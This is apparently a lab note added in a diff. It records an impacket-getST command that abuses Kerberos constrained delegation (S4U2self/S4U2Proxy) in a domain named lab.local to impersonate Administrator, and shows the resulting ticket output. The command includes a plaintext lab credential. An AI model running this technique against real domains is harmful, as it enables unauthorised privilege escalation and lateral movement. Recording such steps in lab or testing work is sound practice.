@@ -1,0 +1,11 @@
+Command:
+  impacket-getST -spn 'cifs/WIN-GFUAGBTPP89.lab.local' \
+    -impersonate Administrator -dc-ip 192.168.84.141 \
+    'lab.local/delegator:Password123'
+
+Result:
+  [*] Getting TGT for user
+  [*] Impersonating Administrator
+  [*] Requesting S4U2self
+  [*] Requesting S4U2Proxy
+  [*] Saving ticket in Administrator@cifs_WIN-GFUAGBTPP89.lab.local@LAB.LOCAL.ccache
